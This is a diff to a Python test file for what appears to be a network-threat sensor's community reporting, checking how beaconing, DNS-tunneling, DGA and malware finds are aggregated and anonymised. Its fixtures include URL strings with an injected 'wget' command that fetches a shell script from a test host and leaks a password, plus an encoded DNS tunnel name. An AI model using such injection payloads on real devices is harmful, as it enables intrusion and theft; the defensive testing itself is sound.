@@ -761,12 +761,20 @@ class ServerTest(Base):
             write("192.168.77.9", "192.168.77.3", "URL", "nas.of-user.example(/x?a=wget%20http:/10.0.0.7/x.sh)", attack, "(heuristic)")
             write("192.168.77.1", "5.6.7.9", "IPORT", "5.6.7.9:8443", "potential periodic beaconing (suspicious)", "(heuristic)")
             write("192.168.77.1", "192.168.77.8", "IPORT", "192.168.77.8:8443", "potential periodic beaconing (suspicious)", "(heuristic)")
+            write("8.8.4.2", "192.168.77.3", "URL", "nas.of-user.example(/x?a=wget%20http:/5.6.7.8:43963/x.sh?who=hunter2)", attack + " (+4 more)", "(heuristic)")
+            write("192.168.77.6", "1.2.3.4", "IPORT", "1.2.3.4:443", "metasploit (malware) (+3 more)")     # what the sensor adds does not hide what it is
+            write("192.168.77.6", "5.6.7.10", "IPORT", "5.6.7.10:9443 (only this device, since 2026-12-01)", "potential periodic beaconing (suspicious)", "(heuristic)")
+            write("192.168.77.7", "10.0.0.53", "DNS", "(c2VjcmV0).tunnel-zone.example", "potential dns tunneling (suspicious)", "(heuristic)")
+            write("192.168.77.7", "10.0.0.53", "DNS", "xqzkvjwpt.example (one of 14 names that do not exist)", "potential dga domains (suspicious)", "(heuristic)")
+            write("192.168.77.7", "10.0.0.53", "IP", "192.168.77.7 (random names, dns tunnel)", "potential malware infection (suspicious)", "(heuristic)")
         report = community.report(DATE)
         found = {(_["how"], _["what"]): _ for _ in report["finds"]}
-        self.assertEqual(set(found), {("name", "new.cc"), ("name", "new.cc/login"), ("name", "www.new.cc"), ("name", "api.ipinfo.example"), ("name", "pubsub.plex.tv"), ("name", "host-of-user.evil.example"),
+        self.assertEqual([(found[_]["infected"], found[_]["beside"]) for _ in (("tunnel", "tunnel-zone.example"), ("generated", "xqzkvjwpt.example"), ("beacon", "5.6.7.10:9443"))], [(1, []), (1, []), (0, ["1.2.3.4:443"])])
+        self.assertEqual((found["server", "5.6.7.8:43963"]["info"], found["attack", "8.8.4.2"]["info"]), ("5.6.7.8:43963/x.sh", attack))
+        self.assertEqual(set(found), {("tunnel", "tunnel-zone.example"), ("generated", "xqzkvjwpt.example"), ("beacon", "5.6.7.10:9443"), ("name", "new.cc"), ("name", "new.cc/login"), ("name", "www.new.cc"), ("name", "api.ipinfo.example"), ("name", "pubsub.plex.tv"), ("name", "host-of-user.evil.example"),
                                       ("server", "5.6.7.8:43963"), ("attack", "8.8.4.1"), ("attack", "8.8.4.2"), ("beacon", "5.6.7.9:8443")})
         self.assertEqual((found["server", "5.6.7.8:43963"]["sources"], found["name", "new.cc"]["beside"], found["beacon", "5.6.7.9:8443"]["beside"]), (2, ["bad.example"], ["bad.example"]))
-        for secret in ("192.168.", "10.0.0.", "of-user.example", "hunter2", "own.example", "mine", "intranet"):
+        for secret in ("192.168.", "10.0.0.", "of-user.example", "hunter2", "own.example", "mine", "intranet", "c2VjcmV0"):
             self.assertNotIn(secret, json.dumps(report))
         config.ENABLE_COMMUNITY_FINDS = False
         less = community.report(DATE)
@@ -777,16 +785,29 @@ class ServerTest(Base):
         lines = ["cc,domain (suspicious),(static)", "bad.example,vidar (malware),(static)", "ipinfo.example,ipinfo (suspicious),(static)", "evil.example,x (malware),(static)", "1.2.3.4:443,metasploit (malware),(static)"]
         self.store.published.load(lines)
         self.store.countries.of = lambda address: {"5.5.1.1": "HR", "5.5.2.1": "TH"}.get(address, "")
-        self.assertEqual(self.post(dict(report, id="%032x" % 1), address="5.5.1.1")[0], 200)
+        old = {"how": "generated", "what": "1fb7749e3424b0f5686a68874c6012c4.cloud.example", "info": "long domain (suspicious)", "events": 900}        # from a sensor before 3.6
+        self.assertEqual(self.post(dict(report, id="%032x" % 1, finds=report["finds"] + [old]), address="5.5.1.1")[0], 200)
         self.assertEqual(self.post(self.network(2, self.entry("cc")), address="5.5.2.1")[0], 200)       # 4.0-rc6 has none
         self.store.refresh()
 
         def what(view, more=""):
             return {_["what"] for _ in self.rows(view, more)}
-        self.assertEqual(what("fresh"), {"5.6.7.8:43963", "new.cc", "new.cc/login", "www.new.cc", "5.6.7.9:8443"})      # the malware server, and what an infected device did
+        self.assertEqual(what("fresh"), {"5.6.7.8:43963", "new.cc", "new.cc/login", "www.new.cc", "5.6.7.9:8443", "5.6.7.10:9443", "tunnel-zone.example", "xqzkvjwpt.example"})      # the malware server, and what an infected device did
         self.assertEqual(what("maybe"), {"8.8.4.1", "8.8.4.2", "pubsub.plex.tv"})                       # below a listed name there is nothing new
         self.assertEqual((self.rows("fresh")[0]["what"], what("fresh", "&q=8443")), ("5.6.7.8:43963", {"5.6.7.9:8443"}))
         self.assertRegex(self.rows("fresh")[0]["hosts"], r"\A1:[0-9a-f]{10}:HR\Z")                      # who it was
+        self.store.decide("bad.example", "false", "a test")
+        self.store.refresh()
+        self.assertEqual((what("fresh"), what("maybe") - {"8.8.4.1", "8.8.4.2", "pubsub.plex.tv"}), ({"5.6.7.8:43963", "tunnel-zone.example", "xqzkvjwpt.example", "5.6.7.10:9443"}, {"new.cc", "new.cc/login", "www.new.cc", "5.6.7.9:8443"}))     # next to a false alarm is nothing
+        self.store.decide("bad.example", None)
+        self.store.published.load(lines + ["new.cc,domain (suspicious),(static)"])                      # the name itself is listed by now
+        self.store.refresh()
+        self.assertFalse({"new.cc", "www.new.cc"} & (what("fresh") | what("maybe")))
+        self.store.published.load(lines[1:])                                                            # .cc has left the list, and what was below it says nothing
+        self.store.refresh()
+        self.assertFalse({"new.cc", "www.new.cc"} & what("fresh"))
+        self.store.published.load(lines)
+        self.store.refresh()
         cc = [_ for _ in self.rows("every") if _["trail"] == "cc"][0]
         self.assertEqual({_["country"]: (_["says_names"], len(_["names"])) for _ in self.rows("reporters", "&id=%d" % cc["id"])}, {"HR": (1, 3), "TH": (0, 0)})
 
